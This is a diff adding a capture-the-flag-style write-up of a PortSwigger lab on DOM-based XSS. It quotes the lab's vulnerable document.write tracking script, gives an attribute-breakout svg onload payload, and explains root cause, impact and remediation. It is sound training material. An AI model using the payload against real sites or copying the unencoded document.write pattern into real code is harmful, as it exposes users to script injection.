@@ -1,0 +1,69 @@
+# DOM XSS in `document.write` Sink Using `location.search`
+
+**Platform:** PortSwigger Web Security Academy
+**Level:** Apprentice
+**Vulnerability:** DOM-based Cross-Site Scripting (XSS)
+**Status:** Solved
+
+## Objective
+Exploit the search tracking script to call the `alert` function.
+
+## Walkthrough
+
+### 1. Search for a test string
+I searched for `ahmed`.
+
+![Test string](screenshots/01-test-string.png)
+
+### 2. Inspect the page
+![Inspect](screenshots/02-inspect.png)
+
+### 3. Find the source and sink
+```javascript
+function trackSearch(query) {
+    document.write('<img src="/resources/images/tracker.gif?searchTerms='+query+'">');
+}
+var query = (new URLSearchParams(window.location.search)).get('search');
+if(query) {
+    trackSearch(query);
+}
+```
+- **Source:** `window.location.search`
+- **Sink:** `document.write`
+
+My string landed inside the `src` attribute of an `<img>` tag.
+
+![Source and sink](screenshots/03-source-and-sink.png)
+
+### 4. Break out of the attribute
+```html
+"><svg onload=alert(1)>
+```
+`">` closes the attribute and the `<img>` tag. The new `<svg>` element then runs `alert(1)` when it loads.
+
+![Payload](screenshots/04-payload.png)
+
+### 5. Result
+The alert fired and the lab was solved.
+
+![Alert](screenshots/05-alert.png)
+
+## Root Cause
+Client-side JavaScript writes URL data into the page as HTML without encoding.
+
+## Impact
+An attacker could send a crafted link that runs script in the victim's browser, then act as that user or read their data.
+
+## Remediation
+- Avoid `document.write`
+- Build elements with DOM APIs and encode the value:
+```javascript
+const img = document.createElement('img');
+img.src = '/resources/images/tracker.gif?searchTerms=' + encodeURIComponent(query);
+document.body.appendChild(img);
+```
+- If HTML must be inserted, sanitize it (for example, with DOMPurify)
+- Add a Content Security Policy as a second layer
+
+---
+*Performed in an intentionally vulnerable training lab. Only test systems you are authorized to test.*
